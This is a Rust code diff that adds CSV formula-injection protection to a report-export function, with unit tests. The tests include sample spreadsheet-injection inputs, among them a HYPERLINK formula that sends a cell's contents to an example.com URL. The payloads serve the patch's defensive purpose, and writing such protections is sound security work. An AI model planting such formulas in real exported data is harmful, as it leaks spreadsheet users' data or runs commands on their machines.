@@ -32,6 +32,7 @@ use registry::{
 };
 use smtp::reporting::inbuxa_send::send_signed;
 use std::{
+    borrow::Cow,
     collections::{BTreeMap, BTreeSet, HashMap},
     sync::Arc,
     time::Duration,
@@ -377,10 +378,19 @@ fn plural(n: u64, one: &str, many: &str) -> String {
 }
 
 fn csv_field(value: &str) -> String {
+    // Text from incoming reports can start like a formula, which a
+    // spreadsheet would run on opening the file: a leading quote keeps it
+    // text (OWASP CSV injection). A number, even a signed one, stays as is.
+    let value =
+        if value.starts_with(['=', '+', '-', '@', '\t', '\r']) && value.parse::<f64>().is_err() {
+            Cow::Owned(format!("'{value}"))
+        } else {
+            Cow::Borrowed(value)
+        };
     if value.contains([',', '"', '\n', '\r']) {
         format!("\"{}\"", value.replace('"', "\"\""))
     } else {
-        value.to_string()
+        value.into_owned()
     }
 }
 
@@ -1464,6 +1474,31 @@ mod tests {
         assert_eq!(
             csv(&["a", "b"], &[vec!["x,y".into(), "say \"hi\"".into()]]),
             "a,b\r\n\"x,y\",\"say \"\"hi\"\"\"\r\n"
+        );
+    }
+
+    #[test]
+    fn csv_neutralises_formulas() {
+        assert_eq!(csv_field("=1+1"), "'=1+1");
+        assert_eq!(csv_field("+cmd"), "'+cmd");
+        assert_eq!(csv_field("-2+3"), "'-2+3");
+        assert_eq!(csv_field("@SUM(A1)"), "'@SUM(A1)");
+        assert_eq!(csv_field("\tx"), "'\tx");
+        assert_eq!(csv_field("\rx"), "\"'\rx\"");
+        assert_eq!(
+            csv_field("=HYPERLINK(\"https://example.com/?\"&A1,\"click\")"),
+            "\"'=HYPERLINK(\"\"https://example.com/?\"\"&A1,\"\"click\"\")\""
+        );
+        // Numbers and ordinary text are untouched
+        for value in ["42", "-5", "+3.5", "mx.example.com", "a=b", "192.0.2.1"] {
+            assert_eq!(csv_field(value), value);
+        }
+        assert_eq!(
+            csv(
+                &["domain", "mx"],
+                &[vec!["example.com".into(), "=1+1".into()]]
+            ),
+            "domain,mx\r\nexample.com,'=1+1\r\n"
         );
     }
 
